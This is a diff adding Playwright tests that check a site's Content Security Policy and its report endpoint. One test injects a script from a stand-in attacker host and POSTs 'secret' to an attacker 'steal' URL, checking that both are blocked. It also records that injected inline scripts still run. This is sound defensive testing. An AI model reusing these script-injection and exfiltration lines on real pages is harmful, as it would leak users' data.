@@ -27,4 +27,42 @@ test.describe("security headers", () => {
       expect(violations).toEqual([]);
     });
   }
+
+  // The browser's own verdict on what the policy would refuse, and on what it would not.
+  test("the policy refuses foreign code and data leaving the site, but not an inline script", async ({ page }) => {
+    await page.goto("/privacy");
+
+    const verdict = await page.evaluate(async () => {
+      const refused: string[] = [];
+      document.addEventListener("securitypolicyviolation", (event) => refused.push(event.effectiveDirective));
+
+      const foreign = document.createElement("script");
+      foreign.src = "https://attacker.invalid/payload.js";
+      document.head.append(foreign);
+      await fetch("https://attacker.invalid/steal", { method: "POST", body: "secret", mode: "no-cors" }).catch(
+        () => {},
+      );
+
+      const inline = document.createElement("script");
+      inline.textContent = "window.inlineScriptRan = true";
+      document.head.append(inline);
+
+      await new Promise((resolve) => setTimeout(resolve, 300));
+      return { refused, inlineScriptRan: (window as { inlineScriptRan?: boolean }).inlineScriptRan === true };
+    });
+
+    expect(verdict.refused).toContain("script-src-elem");
+    expect(verdict.refused).toContain("connect-src");
+    // Known limit, kept visible: Next needs inline scripts, so an injected one is not stopped.
+    expect(verdict.inlineScriptRan).toBe(true);
+  });
+
+  test("the report collector takes a browser's report and anything else without complaint", async ({ request }) => {
+    const report = {
+      "csp-report": { "document-uri": "http://localhost:3100/login", "blocked-uri": "https://x.invalid" },
+    };
+
+    expect((await request.post("/api/csp-report", { data: report })).status()).toBe(204);
+    expect((await request.post("/api/csp-report", { data: "not json at all" })).status()).toBe(204);
+  });
 });
